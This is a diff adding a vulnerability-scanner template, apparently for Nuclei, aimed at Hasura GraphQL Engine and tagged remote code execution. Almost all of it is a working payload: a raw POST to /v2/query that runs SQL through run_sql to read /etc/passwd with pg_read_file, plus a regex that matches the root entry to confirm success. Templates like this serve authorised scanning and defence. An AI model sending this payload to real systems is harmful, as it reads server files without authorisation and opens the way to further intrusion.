@@ -1,0 +1,23 @@
+id: hasura-graphql-psql-exec
+info:
+  name: Hasura GraphQL Engine - Remote Code Execution
+  severity: critical
+  tags:
+  - graphql
+  - edb
+  - hasura
+  - rce
+  - vuln
+requests:
+- raw:
+  - "POST /v2/query HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\n  \"type\": \"bulk\",\n  \"source\"\
+    : \"default\",\n  \"args\":[\n    {\n      \"type\": \"run_sql\",\n      \"args\": {\n        \"source\":\"default\",\n\
+    \        \"sql\":\"SELECT pg_read_file('/etc/passwd',0,100000);\",\n        \"cascade\": false,\n        \"read_only\"\
+    : false\n      }\n    }\n  ]\n}\n"
+  matchers-condition: or
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
